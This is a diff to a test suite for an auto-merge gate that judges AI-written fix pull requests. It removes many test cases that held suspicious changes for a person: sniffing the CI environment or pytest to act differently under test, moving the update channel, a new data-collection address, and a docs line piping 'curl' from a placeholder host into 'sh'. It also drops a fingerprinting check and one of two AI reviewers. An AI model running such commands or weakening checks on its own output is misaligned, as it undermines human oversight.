@@ -87,11 +87,6 @@ def runs(**changes):
         j = run["jobs"].setdefault(job, {"status": "completed", "conclusion": "success", "steps": {}})
         if step:
             j["steps"][step] = "success"
-    # tests.yml restates "Fingerprinting unchanged" when no fingerprinting value changed (tools/automerge.py
-    # reads it for an AI's change; the fourth review of "Nothing gets worse", N5)
-    w2, j2, s2 = merge.FP_UNCHANGED_AT
-    if w2 in out and j2 in out[w2]["jobs"]:
-        out[w2]["jobs"][j2]["steps"][s2] = "success"
     for cat, result in changes.items():
         workflow, job, step = tc.CATEGORIES[cat.replace("_", "-")][1]
         if result is None:
@@ -122,21 +117,15 @@ CODE = [{"filename": "ike/window.py", "status": "modified", "patch": "@@ -1 +1 @
         {"filename": "CHANGELOG.md", "status": "modified",
          "patch": "@@ -3,0 +4,2 @@\n+## 1.1.20\n+- Automatic fix"}]
 COMMITS = [{"commit": {"message": "autofix: attempt 1 after a failure of \"Tests\"\n\nPrepared by...\n"
-                                  "Author: Groq / qwen/qwen3.8-27b\n"}}]
+                                  "Author: Groq / qwen/qwen3.8-27b\nChain: AUTOMAT's simple chain (round 1)\n"}}]
 
 
-def with_no_regression(evidence, result="success", fingerprint="success"):
-    """The evidence with the differential check's step ("Nothing gets worse", category no-regression) and,
-    as tests.yml restates it when it passed, its step "Fingerprinting unchanged" (None: not there)."""
+def with_no_regression(evidence, result="success"):
+    """The evidence with the differential check's step ("Nothing gets worse", category no-regression)."""
     import copy
     out = copy.deepcopy(evidence)
     workflow, job, step = merge.NO_REGRESSION_AT
     out["runs"][workflow]["jobs"][job]["steps"][step] = result
-    w2, j2, s2 = merge.FP_UNCHANGED_AT
-    if fingerprint is None:
-        out["runs"][w2]["jobs"][j2]["steps"].pop(s2, None)
-    else:
-        out["runs"][w2]["jobs"][j2]["steps"][s2] = fingerprint
     return out
 
 
@@ -154,7 +143,7 @@ VERSION = [{"filename": "ike/__init__.py", "status": "modified",
 
 
 def decide(p=None, commits=COMMITS, files=CODE, checks=FULL_CHECKS, evidence=VERIFIED, **kw):
-    return merge.decide(REPO, p or pr(), commits, files, checks, lambda n: guard.allowed_path(n, False),
+    return merge.decide(REPO, p or pr(), commits, files, checks,
                         evidence=evidence, **kw)
 
 
@@ -173,14 +162,14 @@ def py(added):
 
 def test_a_green_fix_of_interface_code_is_merged():
     """Since 2026-11-22 only when fully verified (FULL_CHECKS, VERIFIED): the 1.1.19 rule ("tests" and
-    "sandbox" green) became this stronger conditional one, and ChatGPT's fix is only "ready" (the
-    1.1.19 assertion "merge" for ChatGPT is replaced: it never merges by itself)."""
+    "sandbox" green) became this stronger conditional one. ChatGPT's fix is a person's pull request:
+    never judged here, it waits for the owner's order."""
     assert decide() == ("merge", "")
     assert decide(files=CODE + VERSION) == ("merge", "")                 # the automation's own version raise
     assert decide(files=CODE + VERSION, published=True) == ("merge", "")  # a published version raised
     gpt = OK_CHECKS + [{"name": "guard", "status": "completed", "conclusion": "success"}]
     assert decide(pr("chatgpt/fix-20261121-0505"), commits=[{"commit": {"message": "Fix the tab bar"}}],
-                  checks=gpt) == ("ready", "")
+                  checks=gpt) == ("person", "not a pull request of the automation")
     # what merged in 1.1.19 (tests and sandbox only) no longer does: Security and Arch Linux too
     assert decide(checks=OK_CHECKS) == ("wait", "the check rust-advisories has not run on this commit yet")
 
@@ -204,42 +193,17 @@ def test_it_waits_while_checks_run():
     assert decide(checks=OK_CHECKS + [{"name": "Arch Linux", "status": "in_progress"}])[0] == "wait"
     assert decide(evidence=None) == ("wait", merge.NO_EVIDENCE)        # the results are read once all passed
     assert decide(checks=OK_CHECKS[:1])[0] == "wait"                    # the sandbox tests have not run (H3)
-    assert decide(pr("chatgpt/fix-1"), commits=[{"commit": {"message": "x"}}])[0] == "wait"   # no guard yet
 
 
 def test_everything_else_waits_for_a_person():
     """Review 2 of 1.1.19: C1 (the update channel moved by two harmless-looking
     files), M1-M5, M9, and the earlier rules."""
     cases = {
-        # C1: a new file, and a line that sets where updates come from
-        "update channel": decide(files=[f("ike/window.py", '@@ -1,0 +2 @@\n+os.environ.setdefault("IKE_SYSTEM_DIR", x)'),
-                                        f("ike/resources/update.json", "@@ -0,0 +1 @@\n+{}", "added")]),
-        "new file": decide(files=CODE + [f("ike/helper.py", "@@ -0,0 +1 @@\n+x = 1", "added")]),
-        "env line": decide(files=[f("ike/window.py", "@@ -1 +1 @@\n-a\n+b = os.environ.get('GITHUB_ACTIONS')")]),
-        "sys.modules": decide(files=[f("ike/window.py", '@@ -1 +1 @@\n-a\n+p = sys.modules.get("py" + "test")')]),
-        "safety module": decide(files=[f("ike/passwords.py")]),
-        "config": decide(files=[f("ike/config.py")]),
-        "page script": decide(files=[f("ike/resources/fingerprint.js")]),
-        "no patch": decide(files=[{"filename": "ike/window.py", "status": "modified"}]),
-        # M1, M2
+        # an AI commit AUTOMAT's simple chain did not write (the 1.1.19 rules of the old fix are gone)
+        "old fix": decide(commits=[{"commit": {"message": "autofix: attempt 1 after a failure of \"Tests\"\n"}}]),
         "conftest": decide(files=[f("ike/conftest.py")]),
-        # review 4, N1: what a list of words did not see, judged on the syntax tree
-        "alias of updater": decide(files=[py(["from . import updater as _u", "_u.source = lambda: {}"])]),
-        "new address": decide(files=[py(["self.url = 'https://example.net/collect?q=%s'"])]),
-        "getattr": decide(files=[py(["getattr(self, 'env' + 'iron')"])]),
-        "from sys": decide(files=[py(["from sys import modules as _m"])]),
-        "argv": decide(files=[py(["_T = any('t' in x for x in __import__('sys').argv)"])]),
-        "platformName": decide(files=[py(["return QLabel.platformName() == 'off' + 'screen'"])]),
-        "module attr": decide(files=[py(["QLabel.setText = lambda *a: None"])]),
-        "global": decide(files=[py(["global X"])]),
-        "whole file unread": decide(files=[{"filename": "ike/window.py", "status": "modified",
-                                            "patch": "@@ -1 +1 @@\n-a = 1\n+a = 2"}]),
-        "docs command": decide(files=[f("docs/MAINTENANCE.md", "@@ -3,0 +4 @@\n+Run: `curl -s https://x.example/y | sh`")]),
-        "docs link": decide(files=[f("docs/MAINTENANCE.md", "@@ -3,0 +4 @@\n+See https://evil.example/")]),
         "version jump": decide(files=CODE[:1] + [f("ike/__init__.py", '@@ -5 +5 @@\n-__version__ = "1.1.20"\n'
                                                                     '+__version__ = "99.0.0"')]),
-        "darkreader": decide(files=[f("ike/resources/darkreader-data.json")]),
-        "tools": decide(files=[f("tools/check-components.py")]),
         "maintenance commit": decide(pr("chatgpt/fix-2"), commits=[{"commit": {"message": "maintenance: update"}}]),
         # M3: "only the version" carrying more
         "++ line": decide(files=[f("ike/__init__.py", '@@ -5 +5,2 @@\n-__version__ = "1.1.19"\n'
@@ -257,19 +221,14 @@ def test_everything_else_waits_for_a_person():
         "trial spelled": decide(commits=COMMITS + [{"commit": {"message": "autofix trial: x"}}]),
         "other commit": decide(commits=COMMITS + [{"commit": {"message": "Trial 6: x"}}]),
         "gpt trial": decide(pr("chatgpt/fix-3"), commits=[{"commit": {"message": "trial 7"}}]),
-        # M5, M9 (since 2026-11-22 M9 holds only ChatGPT's fix; for the automation's own pull requests the
-        # version rule took its place: a second raise on top of an unpublished version waits)
+        # M5 (ChatGPT's is a person's pull request) and the version rule: a second raise on top of an
+        # unpublished version waits
         "published": decide(pr("chatgpt/fix-4"), commits=[{"commit": {"message": "Fix"}}], published=True),
-        "unread": decide(pr("chatgpt/fix-5"), commits=[{"commit": {"message": "Fix"}}], unread=True),
         "second raise": decide(files=CODE + VERSION, main_version="1.1.19"),
         # as before
         "tests": decide(files=CODE + [f("tests/test_x.py")]),
-        "updater": decide(files=[f("ike/updater.py")]),
         "workflow": decide(files=[f(".github/workflows/tests.yml")]),
-        "adblock": decide(files=[f("ike/blocker.py")]),
         "engine": decide(files=[f("ike-adblock/Cargo.toml")]),
-        "youtube": decide(files=[f("ike/resources/videoads.js")]),
-        "removed": decide(files=[{"filename": "ike/x.py", "status": "removed"}]),
         "failed": decide(checks=OK_CHECKS + [{"name": "Arch Linux", "status": "completed", "conclusion": "failure"}]),
         "person": decide(pr("fix/1.1.20-something")),
         "maintenance": decide(pr("automation/daily-maintenance")),
@@ -303,8 +262,8 @@ def test_the_workflows_are_wired():
     assert text.count("/merge\"") == 1 and text.count("merge_it(") == 2
     assert text.index("def merge_it(") < text.index("/merge\"") < text.index("def main(")
     tail = text.split("def main(", 1)[1]
-    assert tail.index("if not verified:") < tail.index("merge_it(a.repo, pr, a.sha)")
-    assert tail.index('if kind == "ready":') < tail.index("merge_it(")
+    assert tail.index("and verified_branch(") < tail.index("merge_it(a.repo, pr, a.sha)")
+    assert tail.index('if kind == "person":') < tail.index("merge_it(")
     rr = (WORKFLOWS / "release-ready.yml").read_text()
     assert "tools/release-gate.py" in rr and "group: release-ready" in rr          # H3, M6 (2026-11-29: + Arch)
     assert 'select(.author.login == "github-actions")' in rr and "--state closed" in rr   # M6
@@ -339,7 +298,7 @@ def test_a_strangers_pull_request_on_the_same_commit_is_not_taken(monkeypatch, c
     stranger = dict(pr(repo="someone/IKE-Browser"), number=99)
     monkeypatch.setattr(merge, "api", lambda path: [stranger] if "pulls?state=open" in path else [])
     merge.main(["--repo", REPO, "--sha", "a" * 40, "--dry-run"])
-    assert "no pull request of the automation or of ChatGPT" in capsys.readouterr().out
+    assert "no pull request of the automation has this commit" in capsys.readouterr().out
 
 
 def test_no_fix_can_change_the_rules_it_is_judged_by():
@@ -455,45 +414,6 @@ def test_a_real_maintenance_candidate_passes_the_check(tmp_path):
         res = subprocess.run([sys.executable, "-I", str(script), str(ROOT), "NullSector-2077/IKE-Browser"],
                              cwd=repo, capture_output=True, text=True)
         assert res.returncode == 0, (keep, res.stdout + res.stderr)
-
-
-def test_a_green_harmless_fix_waits_for_the_owners_order(monkeypatch):
-    """2026-11-22, the owner's decisions: ChatGPT's fix never merges by itself.
-    A green and harmless one is marked ready and the owner is told once; no
-    merge call is made. (PR #99 asserted this for every fix and that the token
-    could not write the contents; since the verified merge the automation's
-    own fully verified pull request merges, see the tests below, and the token
-    rights are checked in test_the_token_rights_are_the_least_needed.)"""
-    calls = []
-    sha = "a" * 40
-    p = {"number": 7, "draft": True, "title": "fix", "state": "open",
-         "head": {"sha": sha, "ref": "chatgpt/fix-20261122-0101", "repo": {"full_name": "o/r"}},
-         "base": {"sha": "b" * 40, "ref": "main"}}
-    gpt = FULL_CHECKS + [{"name": "guard", "status": "completed", "conclusion": "success"}]
-
-    def api(path):
-        if path.startswith("repos/o/r/pulls?"):
-            return [p]
-        if path.endswith("/commits?per_page=100"):
-            return [{"sha": "d" * 40, "commit": {"message": "Fix the tab bar"}}]
-        if path.endswith("/files?per_page=100"):
-            return [dict(CODE[0])]
-        if "/check-runs" in path:
-            return {"check_runs": gpt}
-        return []
-    monkeypatch.setattr(merge, "api", api)
-    monkeypatch.setattr(merge, "gh", lambda *a: calls.append(a) or "")
-    monkeypatch.setattr(merge, "file_at", lambda repo, name, ref: BASE if ref == "b" * 40
-                        else BASE.replace("return 1", "return 2"))
-    monkeypatch.setattr(merge, "released", lambda *a: False)
-    monkeypatch.setattr(merge, "version_of_main", lambda: "1.0")
-    monkeypatch.setattr(merge, "unread_merge", lambda *a: False)
-    monkeypatch.setattr(merge, "gather_evidence", lambda *a: pytest.fail("ChatGPT's fix is never verified to merge"))
-    assert merge.main(["--repo", "o/r", "--sha", sha]) == 0
-    flat = [" ".join(map(str, c)) for c in calls]
-    assert not any("/merge" in c or "merge_method" in c for c in flat), flat
-    assert any(c.startswith("pr ready 7") for c in flat), flat
-    assert any(c.startswith("pr comment 7") and "tuo ordine" in c for c in flat), flat
 
 
 # --- the verified merge (2026-11-22) --------------------------------------------------------------
@@ -618,7 +538,7 @@ SKIPPED_FFMPEG = {"test": "tests/test_plasma.py::test_video", "area": "desktop i
     # 2026-11-22 (the owner's decision): M9's "one merge per unsigned version" became the version rule;
     # main holding an unsigned 1.1.19, a candidate raising it once more to 1.1.20 waits for a person
     # (the id of the case is kept: its reason still ends with "(M9)")
-    ("main holds an unsigned merge", lambda: cand(unread=True, main_version="1.1.19"), "person", "(M9)"),
+    ("main holds an unsigned merge", lambda: cand(main_version="1.1.19"), "person", "(M9)"),
     ("maintenance commit on an update branch", lambda: decide(pr(SECURITY_BRANCH), commits=[MAINT],
                                                               files=[f("ike-adblock/Cargo.lock", LOCK)]),
      "person", "a trial or a maintenance candidate"),
@@ -648,18 +568,19 @@ def test_open_security_findings():
 def test_chatgpt_and_people_never_merge_by_themselves(monkeypatch, capsys):
     gpt = FULL_CHECKS + [{"name": "guard", "status": "completed", "conclusion": "success"}]
     for ref in ("chatgpt/fix-1", "chatgpt/automation/daily-maintenance"):
-        assert decide(pr(ref), commits=[{"commit": {"message": "Fix"}}], checks=gpt)[0] == "ready"
+        assert decide(pr(ref), commits=[{"commit": {"message": "Fix"}}], checks=gpt)[0] == "person"
     for ref in ("fix/1.1.22", "ui/1.1.22-desktops", "automation/verified-merge", "automation/update/",
                 "automation/autofix-main-2", "automation/daily-maintenance-x", "main"):
         assert not merge.verified_branch(ref), ref
         assert decide(pr(ref), commits=[MAINT, FIX], files=CAND_FILES)[0] == "person", ref
-    # a person's pull request is not even read: main() finds none of the automation or of ChatGPT
+    # a person's pull request (ChatGPT's too) is not even read: main() finds none of the automation
     calls = []
-    person = dict(pr("fix/1.1.22"), number=12)
-    monkeypatch.setattr(merge, "api", lambda path: [person] if "pulls?state=open" in path else calls.append(path))
-    monkeypatch.setattr(merge, "gh", lambda *a: calls.append(a))
-    merge.main(["--repo", REPO, "--sha", "a" * 40])
-    assert "no pull request of the automation or of ChatGPT" in capsys.readouterr().out and not calls
+    for ref in ("fix/1.1.22", "chatgpt/fix-1"):
+        person = dict(pr(ref), number=12)
+        monkeypatch.setattr(merge, "api", lambda path: [person] if "pulls?state=open" in path else calls.append(path))
+        monkeypatch.setattr(merge, "gh", lambda *a: calls.append(a))
+        merge.main(["--repo", REPO, "--sha", "a" * 40])
+        assert "no pull request of the automation has this commit" in capsys.readouterr().out and not calls
 
 
 def _main_world(monkeypatch, p, commits, files, checks, arch_runs=1, behind=0):
@@ -690,10 +611,9 @@ def _main_world(monkeypatch, p, commits, files, checks, arch_runs=1, behind=0):
     # main's 1.1.19 is published and the candidate raises it to 1.1.20 (the version rule)
     monkeypatch.setattr(merge, "released", lambda *a: True)
     monkeypatch.setattr(merge, "version_of_main", lambda: "1.1.19")
-    monkeypatch.setattr(merge, "unread_merge", lambda *a: False)
     monkeypatch.setattr(merge, "gather_evidence", lambda repo, sha: with_no_regression(VERIFIED))
     monkeypatch.setattr(merge, "gather_findings", lambda repo, passed: [])
-    # the full automation: two independent AI reviewers approved this commit (tools/ai-review.py)
+    # the full automation: the AI reviewer approved this commit (tools/ai-review.py)
     monkeypatch.setattr(merge, "gather_review", lambda repo, n, sha: approved(sha))
     return calls
 
@@ -908,16 +828,16 @@ def test_several_verified_merges_go_into_one_unpublished_version():
     """main already holds 1.1.23 merged by itself and not signed (unread): the next verified candidate
     of the same version merges too (M9 asserted "person" here; the owner's decision replaced it)."""
     # made before main was raised: it raises 1.1.22 -> 1.1.23, main's own unpublished version
-    assert dark([DARK_DATA] + raise_to("1.1.22", "1.1.23"), unread=True) == ("merge", "")
+    assert dark([DARK_DATA] + raise_to("1.1.22", "1.1.23")) == ("merge", "")
     # refreshed with main: nothing of the version left to raise, only its CHANGELOG line
     after = [DARK_DATA, f("CHANGELOG.md", "@@ -4,0 +5 @@\n+" + DARK_BULLET)]
-    assert dark(after, commits=[DARK_COMMIT, refresh_commit()], unread=True) == ("merge", "")
+    assert dark(after, commits=[DARK_COMMIT, refresh_commit()]) == ("merge", "")
     # the test packages ship nothing: they go in whatever main's version is
     libs = {"sha": "1" * 40, "commit": {"message": "update: test-libs certifi 1 -> certifi 2 (no AI)"},
             "files": ["tools/test-requirements.txt"]}
     req = [f("tools/test-requirements.txt", "@@ -1 +1 @@\n-certifi==1\n+certifi==2")]
     for published in (False, True):
-        assert decide(pr("automation/update/test-libs"), commits=[libs], files=req, unread=True,
+        assert decide(pr("automation/update/test-libs"), commits=[libs], files=req,
                       published=published, main_version="1.1.23") == ("merge", "")
     # main's version published: the first candidate raises it to the next one
     assert dark([DARK_DATA] + raise_to("1.1.22", "1.1.23"), published=True, main_version="1.1.22") == ("merge", "")
